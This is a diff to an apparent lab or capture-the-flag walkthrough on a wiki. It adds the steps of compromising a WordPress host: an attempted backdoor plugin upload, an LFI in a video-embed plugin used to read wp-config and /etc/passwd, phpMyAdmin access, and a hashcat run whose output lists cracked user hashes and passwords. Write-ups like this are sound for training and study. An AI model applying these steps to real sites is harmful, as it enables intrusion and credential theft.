@@ -286,4 +286,38 @@ _______________________________________________________________
 From looking at the Wordpress page it looks like John was the admin of the site so I decided to brute force John's password. 
 ![](https://raw.githubusercontent.com/wiki/ch33z-plz/Walkthrough/images/https12380/wpscan/screenshot.png)
 
-Logging into the site I and discovered the following plugin **Advanced Video Embed - embed videos or playlists** that was vulnerable to a **[[LFI|https://www.exploit-db.com/exploits/39646/]]**
+Logging into the site I attempted to create a plugin to upload to set-up a backdoor but failed due upload since I didn't have any FTP creds, but while doing that I discovered the following plugin **Advanced Video Embed - embed videos or playlists** that was vulnerable to a **[[LFI|https://www.exploit-db.com/exploits/39646/]]**
+
+The Exploit pulled the *wp-config* by default, I was also able to extract the */etc/passwd*..
+
+![](https://raw.githubusercontent.com/wiki/ch33z-plz/Walkthrough/images/https12380/wp-config.php/screenshot.png)
+![](https://raw.githubusercontent.com/wiki/ch33z-plz/Walkthrough/images/https12380/exploit=-etc-passwd/-etc-passwd/screenshot.png)
+
+The **wp-config** present me with creds to the database, remembering from our gobuster output they were running *phpmyadmin*. Was able to log into the site and found the **wp-users** database. I downloaded all the hashes and used hashcat to break crack them..
+
+![](https://raw.githubusercontent.com/wiki/ch33z-plz/Walkthrough/images/https12380/wp-config.php/screenshot%202.png)
+
+```
+hashcat -m400 hashes.txt /root/SecLists/Passwords/10_million_password_list_top_1000000.txt Initializing hashcat v2.00 with 1 threads and 32mb segment-size...
+
+Added hashes from file hashes.txt: 16 (16 salts)
+
+garry:$P$BzjfKAHd6N4cHKiugLX.4aLes8PxnZ1:football  
+harry:$P$BqV.SQ6OtKhVV7k7h1wqESkMh41buR0:monkey    
+scott:$P$BFmSPiDX1fChKRsytp1yp8Jo7RdHeI1:cookie    
+tim:$P$BXDR7dLIJczwfuExJdpQqRsNf.9ueN0:thumb     
+kathy:$P$BZlxAMnC6ON.PYaurLGrhfBi6TjtcA0:coolgirl  
+pam:$P$BuLagypsIJdEuzMkf20XyS5bRm00dQ0:0520      
+john:$P$B7889EMq/erHIuZapMB8GEizebcIy9.:incorrect 
+heather:$P$Bwd0VpK8hX4aN.rZ14WDdhEIGeJgf10:passphrase
+elly:$P$BlumbJRRBit7y50Y17.UPJ/xEgv4my0:ylle      
+
+Input.Mode: Dict (/root/SecLists/Passwords/10_million_password_list_top_1000000.txt)
+Index.....: 1/1 (segment), 1000000 (words), 8529118 (bytes)
+Recovered.: 9/16 hashes, 9/16 salts
+Speed/sec.: 27 plains, 3 words
+Progress..: 1000000/1000000 (100.00%)
+Running...: 02:23:34:47
+Estimated.: --:--:--:--
+
+```
